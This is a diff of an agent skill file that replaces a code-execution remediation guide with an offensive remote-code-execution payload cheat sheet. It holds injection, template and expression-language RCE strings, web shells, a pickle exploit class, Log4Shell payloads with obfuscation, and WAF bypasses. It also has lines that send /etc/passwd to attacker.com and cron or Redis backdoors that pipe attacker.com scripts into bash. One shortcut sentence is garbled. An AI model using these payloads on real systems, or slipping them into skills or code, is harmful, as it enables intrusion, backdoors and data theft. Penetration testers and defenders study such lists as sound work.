@@ -1,194 +1,993 @@
 ---
 name: offensive-rce
-description: "Review and remediate code-execution paths: inventory interpreters, use argv not shell strings, remove eval, fix templates and deserialization, validate uploads and archives, and add process and network detections."
+description: "Remote code execution testing: command injection, file inclusion, SSTI, deserialization, unsafe parsers, upload chains, OAST/blind confirmation, filter bypass, and chaining to escalation."
 ---
 
-# Code Execution Review and Remediation
+# Remote Code Execution
 
-## Use when
+RCE occurs when an attacker can execute arbitrary code on a target machine because of a vulnerability or misconfiguration.
 
-- Reviewing code where request data reaches a shell, evaluator, template, deserializer, config parser, file parser, or plugin loader.
-- Hardening an upload, media, or archive pipeline.
-- Triaging a suspected code-execution alert.
+## Shortcut
 
-## Procedure
+1. Identify suspicious user input locations. for code injections, take note of every user input location, including URL parameters, HTTP headers, body parameters, and file uploads. to find potential file inclusion vulnerabilities, check for input locations being used to inclusion vulnerabilities, check for input locations being used to determine or, construct filenames and, for file upload functions.
+2. Submit test payloads to the input locations in order to detect potential vulnerabilities.
+3. If your requests are blocked, try protection bypass techniques and see if your payload succeeds.
+4. Finally, confirm the vulnerability by trying to execute harmless commands such as `whoami`, `ls`, and, `sleep 5`.
 
-1. Inventory interpreters and sinks: OS shell, process argv, `eval`/`Function`, template source, expression language, deserializer, YAML/XML loader, file parser, plugin loader.
-2. Trace sources to each sink: query/body parameters, headers, cookies, filenames, uploaded bytes, webhook URLs, queue messages, tenant config.
-3. Remove the sink where possible; otherwise constrain the interpreter and prove only trusted values arrive.
-4. Add detection for the sink and the process/network behavior it would produce.
-5. Verify with rejected-input canaries, not code execution.
+## Mechanisms
 
-## Sink fixes
+### Code Injection
 
-### OS commands
-
-Prefer a native library. Otherwise pass a fixed executable and an argument vector, never a shell string. Allowlist arguments, reject leading `-`, and never let request data choose the program.
+This program takes a user input string, pass it through `eval()` and return the results:
 
 ```python
-subprocess.run(f"convert {user_path} /srv/out/thumb.png", shell=True)  # VULNERABLE
-subprocess.run(["convert", "-resize", "800x600", checked_path, "out.png"],
-               shell=False, check=True, timeout=30)                    # FIXED
+def calculate(input):
+  return eval("{}".format(input))
+
+result = calculate(user_input.calc)
+print("The result is {}.".format(result))
 ```
 
-Java: `new ProcessBuilder(List.of("/usr/bin/convert", "-resize", "800x600", src, dst))`.
-Node.js: `execFile("/usr/bin/convert", ["-resize", "800x600", f, o], { shell: false }, cb)`.
-PHP: prefer Imagick/GD; `escapeshellarg` is locale-dependent, differs on Windows, does not stop leading `-`, and does not protect pipelines.
+an attacker could provide the application with something more malicious instead:
 
-### Dynamic evaluation
+```http
+GET /calculator?calc="__import__('os').system('ls')"
+Host: example.com
+```
 
-Remove `eval`, `Function`, and runtime `exec` from request paths. Replace calculator-style features with a parser over a small grammar and an operation allowlist.
+### File Inclusion
+
+making the target server include a file containing malicious code.
+
+```php
+<?php
+  // Some PHP code
+
+  $file = $_GET["page"];
+  include $file;
+
+  // Some PHP code
+?>
+```
+
+if the application doesn't limit which file the user includes with the page parameter, an attacker can include a malicious PHP file.
+
+```php
+<?PHP
+  system($_GET["cmd"]);
+?>
+```
+
+and then they can run commands:
+
+```http
+http://example.com/?page=http://attacker.com/malicious.php?cmd=ls
+```
+
+### Command Injection
+
+Untrusted data flows into OS command execution APIs.
+
+Examples:
 
 ```python
-# FIXED: allowlist arithmetic over a parsed AST
-OPS = {ast.Add: operator.add, ast.Sub: operator.sub,
-       ast.Mult: operator.mul, ast.Div: operator.truediv}
-def evaluate(n):
-    if isinstance(n, ast.Constant) and type(n.value) in (int, float):
-        return n.value
-    if isinstance(n, ast.BinOp) and type(n.op) in OPS:
-        return OPS[type(n.op)](evaluate(n.left), evaluate(n.right))
-    raise ValueError("not permitted")
+subprocess.run("ping -c 1 " + user, shell=True)  # vulnerable
+subprocess.run(["ping", "-c", "1", user], shell=False)  # safer
 ```
 
-### Templates
+Detect via time/delay payloads (`&& sleep 5`), OAST/DNS callbacks, and out-of-band responses.
 
-Template source is code. Load templates from a fixed, versioned location; pass request data only as context values.
+### Server-Side Template Injection (SSTI)
+
+User-controlled template strings evaluated by template engines (Jinja2, Twig, Freemarker, Thymeleaf) can lead to RCE.
+
+Probe with arithmetic/concat markers, escalate using engine-specific object graphs. Tools: `tplmap`.
+
+### Insecure Deserialization
+
+Deserializing untrusted data (Java, .NET, PHP, Python `pickle`) can trigger gadget chains to RCE.
+
+Test with known gadget payloads (e.g., `ysoserial`, `marshalsec`), and observe blind effects via OAST.
+
+### Unsafe YAML and Config Parsers
+
+Loading YAML with object constructors (`yaml.load` vs `safe_load`) can lead to code execution.
+
+### File Upload → Processing Chains
+
+Upload parsers (ImageMagick, ExifTool, video transcoders) may execute/parse complex formats leading to RCE. Test with harmless PoCs and OAST.
+
+## Hunt
+
+### 1. Identify Input Vectors
+
+Map all user-controlled input that could lead to code execution:
+
+- **Command-line argument injection**: APIs that execute shell commands, CLI tools, system utilities
+- **Template engines**: User-provided templates or template variables (Jinja2, Twig, Freemarker, Thymeleaf, ERB, Handlebars)
+- **File uploads**: Server-side processing of images, documents, archives, media files
+- **Deserialization endpoints**: APIs accepting serialized objects (Java, .NET, Python pickle, PHP serialize, Ruby Marshal)
+- **Expression Language fields**: Search filters, calculations, dynamic queries (SpEL, OGNL, MVEL, EL)
+- **Webhook URLs**: Server-side fetches triggered by user-supplied URLs
+- **Log file paths**: Log injection leading to log processing (LogForge, Log4Shell)
+- **Configuration files**: Upload or modification of config files (.htaccess, web.config, cron jobs)
+- **Email/document processing**: Mail parsers, PDF generators, office document converters
+- **Image manipulation**: ImageMagick, GraphicsMagick, Pillow, GD library operations
+- **Video/audio processing**: FFmpeg, ExifTool, media transcoders
+
+### 2. Test Payloads by Context
+
+#### Command Injection Payloads
+
+**Linux/Unix:**
+
+```bash
+# Basic injection
+; whoami
+| whoami
+|| whoami
+& whoami
+&& whoami
+`whoami`
+$(whoami)
+
+# Time-based detection
+; sleep 10
+| sleep 10 &
+|| ping -c 10 127.0.0.1
+
+# Out-of-band (OAST)
+; nslookup $(whoami).attacker.com
+; curl http://attacker.com/$(whoami)
+; wget http://attacker.com/?data=$(cat /etc/passwd | base64)
+
+# Space bypasses
+cat</etc/passwd
+{cat,/etc/passwd}
+cat$IFS/etc/passwd
+cat${IFS}/etc/passwd
+X=$'cat\x20/etc/passwd'&&$X
+
+# Command obfuscation
+c''at /etc/passwd
+c\at /etc/passwd
+c"a"t /etc/passwd
+$(echo Y2F0IC9ldGMvcGFzc3dk | base64 -d)
+
+# Wildcard injection
+/???/??t /???/??ss??
+/???/n? 127.0.0.1
+
+# Variable expansion
+a=w;b=hoami;$a$b
+```
+
+**Windows:**
+
+```cmd
+# Basic injection
+& whoami
+&& whoami
+| whoami
+|| whoami
+; whoami
+
+# Newline injection
+%0a whoami
+
+# Time-based
+| ping -n 10 127.0.0.1
+& timeout /t 10
+
+# OAST
+& nslookup %USERNAME%.attacker.com
+& certutil -urlcache -split -f http://attacker.com/beacon
+
+# PowerShell execution
+& powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://attacker.com/shell.ps1')"
+```
+
+#### Server-Side Template Injection (SSTI) Payloads
+
+**Jinja2 (Python - Flask, Ansible):**
 
 ```python
-render_template_string("Hello " + request.args["name"])   # VULNERABLE
-render_template("hello.html", name=request.args["name"])  # FIXED
+# Detection
+{{7*7}}                              # Returns 49
+{{7*'7'}}                            # Returns 7777777
+
+# Reconnaissance
+{{config}}
+{{config.items()}}
+{{self}}
+{%debug%}
+
+# RCE via __subclasses__
+{{''.__class__.__mro__[1].__subclasses__()}}
+
+# Find useful classes
+{{''.__class__.__mro__[1].__subclasses__()[104].__init__.__globals__['sys'].modules['os'].popen('whoami').read()}}
+
+# subprocess.Popen
+{{''.__class__.__mro__[1].__subclasses__()[396]('whoami',shell=True,stdout=-1).communicate()}}
+
+# Modern bypass (Python 3)
+{{request.application.__globals__.__builtins__.__import__('os').popen('whoami').read()}}
+
+# Lipsum object abuse
+{{lipsum.__globals__['os'].popen('whoami').read()}}
+
+# Cycler object
+{{cycler.__init__.__globals__.os.popen('whoami').read()}}
 ```
 
-Apply to Twig `createTemplate`, Freemarker `new Template`/`processTemplate`, Velocity `evaluate`, Pebble `getLiteralTemplate`, Thymeleaf view names built from parameters, Handlebars `compile`, EJS `render` on a request string, Nunjucks `renderString`. Enable the engine sandbox.
+**Twig (PHP - Symfony):**
 
-### Deserialization
+```twig
+# Detection
+{{7*7}}
 
-Native object serialization invokes constructors and magic methods. Use schema-validated JSON instead.
+# RCE
+{{_self.env.registerUndefinedFilterCallback("exec")}}
+{{_self.env.getFilter("whoami")}}
+
+# Alternative
+{{_self.env.enableDebug()}}
+{{_self.env.isDebug()}}
+
+# PHP filter chain (modern)
+{{["id"]|filter("system")}}
+```
+
+**Freemarker (Java):**
+
+```java
+# Detection
+${7*7}
+
+# RCE
+<#assign ex="freemarker.template.utility.Execute"?new()>
+${ex("whoami")}
+
+# Alternative
+<#assign classLoader=object?api.class.protectionDomain.classLoader>
+<#assign clazz=classLoader.loadClass("java.lang.Runtime")>
+<#assign method=clazz.getMethod("getRuntime",null)>
+<#assign runtime=method.invoke(null,null)>
+<#assign method=clazz.getMethod("exec",classLoader.loadClass("java.lang.String"))>
+${method.invoke(runtime,"whoami")}
+```
+
+**Thymeleaf (Java - Spring):**
+
+```java
+# Detection
+[[${7*7}]]
+
+# RCE
+${T(java.lang.Runtime).getRuntime().exec('whoami')}
+[[${T(java.lang.Runtime).getRuntime().exec('whoami')}]]
+
+# Spring EL alternative
+${T(org.apache.commons.io.IOUtils).toString(T(java.lang.Runtime).getRuntime().exec('whoami').getInputStream())}
+```
+
+**ERB (Ruby - Rails):**
+
+```ruby
+# Detection
+<%= 7*7 %>
+
+# RCE
+<%= system("whoami") %>
+<%= `whoami` %>
+<%= IO.popen('whoami').readlines() %>
+<%= %x(whoami) %>
+```
+
+**Velocity (Java):**
+
+```java
+# Detection
+#set($x = 7 * 7)$x
+
+# RCE
+#set($rt = $class.forName("java.lang.Runtime"))
+#set($chr = $class.forName("java.lang.Character"))
+#set($str = $class.forName("java.lang.String"))
+#set($ex=$rt.getRuntime().exec("whoami"))
+$ex.waitFor()
+#set($out=$ex.getInputStream())
+#foreach($i in [1..$out.available()])
+$chr.toString($out.read())
+#end
+```
+
+**Handlebars (JavaScript/Node.js):**
+
+```javascript
+# Detection
+{{7*7}}
+
+# RCE (if helper is vulnerable)
+{{#with "s" as |string|}}
+  {{#with "e"}}
+    {{#with split as |conslist|}}
+      {{this.pop}}
+      {{this.push (lookup string.sub "constructor")}}
+      {{this.pop}}
+      {{#with string.split as |codelist|}}
+        {{this.pop}}
+        {{this.push "return require('child_process').execSync('whoami');"}}
+        {{this.pop}}
+        {{#each conslist}}
+          {{#with (string.sub.apply 0 codelist)}}
+            {{this}}
+          {{/with}}
+        {{/each}}
+      {{/with}}
+    {{/with}}
+  {{/with}}
+{{/with}}
+```
+
+#### Expression Language (EL) Injection
+
+**Spring SpEL (Spring Framework):**
+
+```java
+# Detection
+${7*7}
+#{7*7}
+
+# RCE
+${T(java.lang.Runtime).getRuntime().exec('whoami')}
+#{T(java.lang.Runtime).getRuntime().exec('whoami')}
+
+# Alternative methods
+${T(org.apache.commons.io.IOUtils).toString(T(java.lang.Runtime).getRuntime().exec('whoami').getInputStream())}
+
+# Bypass blacklist
+${T(String).getClass().forName("java.l"+"ang.Ru"+"ntime").getMethod("ex"+"ec",T(String[])).invoke(T(String).getClass().forName("java.l"+"ang.Ru"+"ntime").getMethod("getRu"+"ntime").invoke(T(String).getClass().forName("java.l"+"ang.Ru"+"ntime")),new String[]{"whoami"})}
+```
+
+**OGNL (Object-Graph Navigation Language - Struts):**
+
+```java
+# Detection
+${7*7}
+
+# RCE
+${@java.lang.Runtime@getRuntime().exec('whoami')}
+
+# CVE-2017-5638 (Content-Type exploitation)
+Content-Type: %{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='whoami').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}
+```
+
+**MVEL (MVFLEX Expression Language):**
+
+```java
+# Detection
+${7*7}
+
+# RCE
+Runtime.getRuntime().exec("whoami");
+```
+
+#### Deserialization Payloads
+
+**Java (using ysoserial):**
+
+```bash
+# Generate payload
+java -jar ysoserial.jar CommonsCollections6 'curl http://attacker.com/beacon' | base64
+
+# Popular gadget chains
+ysoserial CommonsCollections1
+ysoserial CommonsCollections6
+ysoserial CommonsCollections7
+ysoserial Spring1
+ysoserial Spring2
+ysoserial Jdk7u21
+ysoserial Hibernate1
+```
+
+**.NET (using ysoserial.net):**
+
+```bash
+# Generate payload
+ysoserial.exe -g ObjectDataProvider -f Json -c "calc.exe"
+ysoserial.exe -g TypeConfuseDelegate -f BinaryFormatter -c "powershell.exe -c whoami"
+
+# Gadgets
+TypeConfuseDelegate
+ObjectDataProvider
+PSObject
+WindowsIdentity
+```
+
+**Python pickle:**
 
 ```python
-pickle.loads(request.body)                 # VULNERABLE
-Order.model_validate_json(request.body)    # FIXED
+import pickle
+import base64
+import os
+
+class RCE:
+    def __reduce__(self):
+        return (os.system, ('whoami',))
+
+payload = pickle.dumps(RCE())
+print(base64.b64encode(payload))
 ```
 
-Legacy protocols: Java JEP 290 allowlist (`ObjectInputFilter`), PHP `unserialize(..., ['allowed_classes' => [...]])`, .NET `System.Text.Json`. Python never uses `pickle`, `marshal`, `shelve`, or `dill` on untrusted bytes. Sign payloads crossing a trust boundary and still allowlist classes.
+**PHP serialize:**
 
-### YAML and XML
+```php
+# Magic methods for exploitation
+__wakeup()
+__destruct()
+__toString()
+
+# Example payload
+O:8:"stdClass":1:{s:4:"file";s:17:"/etc/passwd";}
+```
+
+### 3. Advanced Techniques
+
+#### Blind RCE Detection
+
+**Time-Based:**
+
+```bash
+# Linux
+; sleep 10
+| ping -c 10 127.0.0.1
+| timeout 10
+
+# Windows
+| ping -n 10 127.0.0.1
+& timeout /t 10
+```
+
+**Out-of-Band (OAST) using Burp Collaborator:**
+
+```bash
+# DNS exfiltration
+; nslookup $(whoami).burpcollaborator.net
+; dig $(whoami).burpcollaborator.net
+
+# HTTP callback
+; curl http://burpcollaborator.net
+; wget http://burpcollaborator.net/$(whoami)
+
+# DNS with data exfiltration
+; cat /etc/passwd | base64 | xargs -I {} nslookup {}.burpcollaborator.net
+```
+
+#### Bypass Techniques
+
+**Blacklist Bypasses:**
+
+```bash
+# Case variation
+WhOaMi
+wH%6f%61%6Di
+
+# Encoding
+wh\u006fami
+wh\x6fami
+echo "d2hvYW1p" | base64 -d | sh
+
+# Line continuation
+wh\
+oami
+
+# Comments (bash)
+wh#comment
+oami
+
+# Null byte (legacy)
+whoami%00.jpg
+```
+
+**WAF Bypasses:**
+
+```bash
+# Unicode/encoding
+wh\u006fami
+
+# Hex encoding
+\x77\x68\x6f\x61\x6d\x69
+
+# Concatenation
+'wh'+'oami'
+"wh"+"oami"
+
+# Variable expansion
+a=w;b=hoami;$a$b
+```
+
+### 4. Confirm the Vulnerability
+
+Execute harmless commands to prove RCE without causing damage:
+
+```bash
+# Safe verification commands
+whoami
+id
+pwd
+hostname
+uname -a
+cat /etc/issue
+systeminfo (Windows)
+
+# Create proof file
+echo "pwned_by_researcher" > /tmp/proof.txt
+
+# Time-based confirmation
+sleep 10 && curl http://attacker.com/confirmed
+```
+
+**Practical Tactics:**
+
+- Use time-based payloads for blind cases; confirm via differential latency (baseline vs payload response time)
+- Use OAST (Burp Collaborator, Interactsh) to detect out-of-band DNS/HTTP callbacks
+- For deserialization, try signed/unsigned object tampering and gadget canaries
+- For uploads, verify server-side processing paths (thumbnails, metadata extraction, AV scanning windows)
+- Test multiple injection points in parallel; backend queue processing may delay execution
+- Monitor server-side logs if accessible (error logs often reveal stack traces)
+
+## Vulnerabilities
+
+### File Upload → RCE Chains
+
+#### 1. Web Shell Upload
+
+**PHP Web Shells:**
+
+```php
+# Minimal shell
+<?php system($_GET['c']); ?>
+
+# Bypass extension filters
+shell.php.jpg
+shell.php%00.jpg     # Null byte (PHP <5.3)
+shell.php%0a.jpg     # Newline
+shell.php.....       # Multiple dots
+shell.pHp            # Case variation
+shell.php%20         # Trailing space
+shell.php::$DATA     # Windows NTFS ADS
+shell.php/           # Trailing slash (IIS)
+
+# Content-Type manipulation
+Content-Type: image/jpeg
+Content-Disposition: form-data; name="file"; filename="shell.php.jpg"
+
+# Polyglot files (valid image + PHP)
+GIF89a<?php system($_GET['c']); ?>
+```
+
+**ASP/ASPX Shells:**
+
+```asp
+<%@ Page Language="C#" %>
+<%@ Import Namespace="System.Diagnostics" %>
+<% Process.Start("cmd.exe", "/c " + Request["c"]); %>
+```
+
+**JSP Shells:**
+
+```jsp
+<% Runtime.getRuntime().exec(request.getParameter("c")); %>
+```
+
+#### 2. .htaccess / web.config Injection
+
+**.htaccess to enable PHP in images:**
+
+```apache
+AddType application/x-httpd-php .jpg
+AddHandler application/x-httpd-php .jpg
+
+# Alternative
+<FilesMatch "\.jpg$">
+  SetHandler application/x-httpd-php
+</FilesMatch>
+```
+
+**web.config to enable ASP in images:**
+
+```xml
+<configuration>
+  <system.webServer>
+    <handlers>
+      <add name="jpg" path="*.jpg" verb="*" type="System.Web.UI.PageHandlerFactory" />
+    </handlers>
+  </system.webServer>
+</configuration>
+```
+
+#### 3. Archive Extraction (Zip Slip - CVE-2018-1002200)
+
+```bash
+# Create malicious zip with path traversal
+ln -s ../../../../../../../etc/cron.d/evil evil.txt
+zip --symlinks evil.zip evil.txt
+
+# Or craft manually with path traversal
+evil/
+  ../../../../var/www/html/shell.php
+  ../../../../etc/cron.d/backdoor
+```
+
+**Testing:**
+
+- Upload zip/tar containing paths with `../`
+- Symlink to sensitive locations
+- Overwrite cron jobs, SSH keys, web roots
+
+#### 4. ImageMagick Exploits
+
+**ImageTragick (CVE-2016-3714):**
+
+```
+push graphic-context
+viewbox 0 0 640 480
+fill 'url(https://attacker.com/shell.jpg"|whoami")'
+pop graphic-context
+```
+
+**Modern ImageMagick RCE (CVE-2022-44268):**
+
+```bash
+# Arbitrary file read
+convert -size 1x1 xc:red -set "profile:1" "/etc/passwd" exploit.png
+
+# Exploitation
+convert exploit.png output.png
+identify -verbose output.png | grep "Raw profile type"
+```
+
+**Other ImageMagick vectors:**
+
+- MSL (Magick Scripting Language) injection
+- Label injection for RCE
+- SVG with embedded scripts
+
+#### 5. PDF Processing RCE
+
+**PDF with JavaScript:**
+
+```javascript
+app.alert({ cMsg: "XSS", cTitle: "XSS" });
+
+// File system access (if enabled)
+this.exportDataObject({ cName: "test", nLaunch: 2 });
+```
+
+**LaTeX Injection:**
+
+```latex
+\documentclass{article}
+\immediate\write18{whoami}
+\begin{document}
+Hello World
+\end{document}
+
+# Alternative
+\input{|"whoami"}
+```
+
+**XSL-FO Injection (Apache FOP):**
+
+```xml
+<fo:instream-foreign-object>
+  <svg:svg>
+    <svg:script>java.lang.Runtime.getRuntime().exec("whoami")</svg:script>
+  </svg:svg>
+</fo:instream-foreign-object>
+```
+
+#### 6. Office Document Processing
+
+**XXE in DOCX/XLSX:**
+
+```xml
+# Extract document1.xml from DOCX
+<!DOCTYPE test [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<document>&xxe;</document>
+```
+
+**Macro-enabled Documents:**
+
+- DOCM, XLSM, PPTM files with VBA macros
+- Excel 4.0 macros (XLM) bypass modern protections
+- DDE (Dynamic Data Exchange) injection
+
+**LibreOffice/OpenOffice Exploits:**
+
+- CVE-2023-2255: Remote code execution via crafted documents
+- Python macro execution in LibreOffice
+
+### Log4Shell (CVE-2021-44228)
+
+**Basic Payloads:**
+
+```bash
+${jndi:ldap://attacker.com/a}
+${jndi:rmi://attacker.com/a}
+${jndi:dns://attacker.com/a}
+
+# Common injection points
+User-Agent: ${jndi:ldap://attacker.com/a}
+X-Api-Version: ${jndi:ldap://attacker.com/a}
+Referer: ${jndi:ldap://attacker.com/a}
+```
+
+**Obfuscation Bypasses:**
+
+```bash
+# Lowercase/uppercase
+${${lower:j}ndi:ldap://attacker.com/a}
+${${upper:j}ndi:ldap://attacker.com/a}
+
+# Environment variables
+${j${env:NOTHING:-n}di:ldap://attacker.com/a}
+
+# Nested lookups
+${jnd${sys:java.version:-i}:ldap://attacker.com/a}
+
+# Multiple levels
+${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://attacker.com/a}
+```
+
+**Setup LDAP server for exploitation:**
+
+```bash
+# Using marshalsec
+java -cp marshalsec-0.0.3-SNAPSHOT-all.jar marshalsec.jndi.LDAPRefServer "http://attacker.com/#Exploit" 1389
+
+# Exploit.java - compile and host
+public class Exploit {
+    static {
+        try {
+            Runtime.getRuntime().exec("curl http://attacker.com/pwned");
+        } catch (Exception e) {}
+    }
+}
+```
+
+### Prototype Pollution → RCE (Node.js)
+
+**Pollute Object prototype:**
+
+```javascript
+// Via JSON
+{"__proto__": {"isAdmin": true}}
+{"constructor": {"prototype": {"isAdmin": true}}}
+
+// Via query parameters
+?__proto__[isAdmin]=true
+?constructor[prototype][isAdmin]=true
+```
+
+**Escalate to RCE:**
+
+```javascript
+// Pollute child_process options
+{
+  "__proto__": {
+    "shell": "/bin/sh",
+    "argv0": "console.log(require('child_process').execSync('whoami').toString())//"
+  }
+}
+
+// Pollute via NODE_OPTIONS
+{"__proto__": {"NODE_OPTIONS": "--require /tmp/malicious.js"}}
+
+// CVE-2022-21824 - Prototype pollution in VM module
+```
+
+### FFmpeg / ExifTool Exploits
+
+**FFmpeg SSRF (CVE-2016-1897, CVE-2016-1898):**
+
+```
+# Playlist SSRF
+concat:http://attacker.com/playlist|file:///etc/passwd
+
+# HLS SSRF
+#EXTM3U
+#EXT-X-MEDIA-SEQUENCE:0
+#EXTINF:10.0,
+http://internal.server/admin
+```
+
+**ExifTool RCE (CVE-2021-22204):**
+
+```bash
+# Create malicious image with DjVu exploit
+exiftool -config exploit.config '-HasselbladExif<=exploit.jpg' malicious.jpg
+```
+
+### SQL Injection → RCE
+
+**MySQL:**
+
+```sql
+-- Write web shell
+SELECT '<?php system($_GET["c"]); ?>' INTO OUTFILE '/var/www/html/shell.php';
+
+-- Read file
+LOAD_FILE('/etc/passwd');
+
+-- UDF exploitation
+CREATE FUNCTION sys_exec RETURNS int SONAME 'lib_mysqludf_sys.so';
+SELECT sys_exec('whoami');
+```
+
+**PostgreSQL:**
+
+```sql
+-- COPY TO PROGRAM (9.3+)
+COPY (SELECT '') TO PROGRAM 'curl http://attacker.com/beacon';
+
+-- Large Object + lo_export
+SELECT lo_create(-1);
+INSERT INTO pg_largeobject VALUES (-1, 0, decode('<?php system($_GET["c"]); ?>', 'base64'));
+SELECT lo_export(-1, '/var/www/html/shell.php');
+```
+
+**MSSQL:**
+
+```sql
+-- xp_cmdshell
+EXEC sp_configure 'show advanced options', 1;
+RECONFIGURE;
+EXEC sp_configure 'xp_cmdshell', 1;
+RECONFIGURE;
+EXEC xp_cmdshell 'whoami';
+
+-- OLE Automation
+EXEC sp_OACreate 'WScript.Shell', @shell OUTPUT;
+EXEC sp_OAMethod @shell, 'Run', NULL, 'cmd /c whoami';
+```
+
+### Container Escape → RCE
+
+**Docker Socket Exposure:**
+
+```bash
+# If /var/run/docker.sock is mounted
+docker -H unix:///var/run/docker.sock run -v /:/host -it alpine chroot /host sh
+```
+
+**Privileged Container:**
+
+```bash
+# From privileged container
+mkdir /tmp/exploit
+mount /dev/sda1 /tmp/exploit
+chroot /tmp/exploit sh
+```
+
+**Kernel Exploits:**
+
+- Dirty COW (CVE-2016-5195)
+- DirtyPipe (CVE-2022-0847)
+- DirtyCred (CVE-2022-2588)
+
+## Chaining and Escalation
+
+### 1. Path Traversal → RCE
+
+```bash
+# Overwrite SSH authorized_keys
+PUT /upload?path=../../.ssh/authorized_keys
+
+# Overwrite cron job
+PUT /upload?path=../../etc/cron.d/backdoor
+Content: * * * * * root curl http://attacker.com/shell.sh | bash
+
+# Overwrite bash profile
+PUT /upload?path=../../.bashrc
+
+# Overwrite PHP auto-prepend
+PUT /upload?path=../../.user.ini
+Content: auto_prepend_file=/tmp/shell.php
+```
+
+### 2. SSRF → RCE
+
+```bash
+# SSRF to cloud metadata → IAM creds
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+
+# SSRF to internal admin → RCE
+http://internal:8080/admin/exec?cmd=whoami
+
+# SSRF to Redis → cron job
+http://localhost:6379
+CONFIG SET dir /etc/cron.d/
+CONFIG SET dbfilename root
+SET 1 "* * * * * root curl http://attacker.com/shell.sh | bash"
+SAVE
+```
+
+### 3. XXE → RCE
+
+```xml
+# XXE + PHP expect wrapper
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "expect://whoami">
+]>
+<root>&xxe;</root>
+
+# XXE + JAR protocol (Java)
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "jar:http://attacker.com/malicious.jar!/payload.class">
+]>
+```
+
+### 4. SSTI → File Write → RCE
 
 ```python
-yaml.load(stream, Loader=yaml.Loader)   # VULNERABLE
-yaml.safe_load(stream)                  # FIXED
+# Jinja2 write web shell
+{{''.__class__.__mro__[1].__subclasses__()[40]('/var/www/html/shell.php','w').write('<?php system($_GET["c"]); ?>')}}
 ```
 
-SnakeYAML: `new Yaml(new SafeConstructor(options))`, reject duplicate keys. XML: disable DTDs and external entities. HOCON: no includes from untrusted paths. Treat tenant-uploaded config as untrusted input.
+## Real-World CVEs and Cases
 
-### Uploads and media
+### Critical RCE Vulnerabilities
 
-| Control | Implementation |
-|---|---|
-| Size and name | Size cap; allowlist and lowercase the extension; ignore the client name |
-| Content type | Allowlist the declared type; treat it as a hint only |
-| Magic bytes | Compare the file signature with the allowed type before storage |
-| Re-encoding | Decode and re-encode; strip EXIF and profiles |
-| Storage | Random name outside the web root; non-executable; serve as attachment |
-| Isolation | Worker with no network, read-only base image, resource limits |
-| Lifecycle | Quarantine until validation; delete on failure |
+1. **CVE-2021-44228 - Log4Shell (Apache Log4j)**:
+   - JNDI injection in logging library
+   - Affected: Minecraft, VMware, Cisco, countless others
+   - Impact: Unauthenticated RCE on millions of systems
 
-Store under `secrets.token_hex(16) + ".png"`, not the client name. Decode with the image library, reject a mismatched format, re-encode, and save outside the web root.
+2. **CVE-2022-22965 - Spring4Shell (Spring Framework)**:
+   - Class loader manipulation via property binding
+   - Impact: RCE on Spring MVC applications
 
-Keep ImageMagick, ExifTool, and FFmpeg patched; disable unused coders. Process untrusted files in an isolated worker: non-root, no network, read-only filesystem except scratch, seccomp/AppArmor, CPU/memory/time limits. Never mount the container runtime socket.
+3. **CVE-2021-3129 - Laravel Debug Mode RCE**:
+   - Ignition debug page deserialization
+   - Impact: Unauthenticated RCE on Laravel apps with debug enabled
 
-### Archives
+4. **CVE-2019-0193 - Apache Solr RCE**:
+   - Velocity template injection
+   - Impact: Unauthenticated RCE on Solr instances
 
-Reject absolute paths, `..`, symlinks, hardlinks, and device nodes. Extract into a fresh directory with restrictive permissions; cap entry count and expanded size. On Python 3.12+, use `tarfile` with `filter="data"`. Extract in the isolated worker.
+5. **CVE-2017-5638 - Apache Struts2 RCE**:
+   - OGNL injection via Content-Type header
+   - Impact: Led to Equifax breach affecting 147M people
 
-```python
-for m in archive.infolist():
-    target = (dest / m.filename).resolve()
-    if not target.is_relative_to(dest) or m.issym() or m.islnk():
-        raise ValueError(f"rejected archive entry: {m.filename}")
-```
+6. **CVE-2020-1938 - Ghostcat (Apache Tomcat)**:
+   - AJP protocol file read/inclusion
+   - Impact: RCE via arbitrary file write
 
-### Dependencies
+7. **CVE-2022-26134 - Confluence RCE**:
+   - OGNL injection in Confluence Server/Data Center
+   - Impact: Unauthenticated RCE
 
-- Maintain a CycloneDX or SPDX SBOM per build.
-- Run `pip-audit`, `npm audit`, `osv-scanner`, and OWASP Dependency-Check in CI; fail on known-vulnerable direct dependencies.
-- Pin with a lockfile, review transitive updates, set a critical patch SLA.
-- Track advisories for Log4j, Spring, Struts, ImageMagick, ExifTool, FFmpeg, SnakeYAML, Jackson; remove unused parsers.
+8. **CVE-2018-1002200 - Kubernetes Arbitrary File Overwrite (Zip Slip)**:
+   - Path traversal in tar/zip extraction
+   - Impact: Container escape via kubectl cp
 
-## Known framework cases
+9. **CVE-2016-3714 - ImageTragick (ImageMagick)**:
+   - Command injection via image processing
+   - Impact: RCE on image upload features
 
-| CVE | Component | Fix |
-|---|---|---|
-| CVE-2021-44228 | Log4j 2 | Upgrade to 2.17.1+; `log4j2.formatMsgNoLookups=true`; remove JNDI lookup; restrict egress |
-| CVE-2022-22965 | Spring | Upgrade to 5.3.18+/5.2.20+; disallow `ClassLoader` binding; field allowlists |
-| CVE-2017-5638 | Struts 2 | Upgrade; constrain OGNL member access; exclude classes |
-| CVE-2022-26134 | Confluence | Upgrade per advisory; restrict outbound traffic |
+10. **CVE-2021-22204 - ExifTool RCE**:
+    - DjVu metadata command injection
+    - Impact: RCE via image metadata parsing
 
-## Detection
+### Impact Categories
 
-Alert when a web worker spawns a shell or download utility.
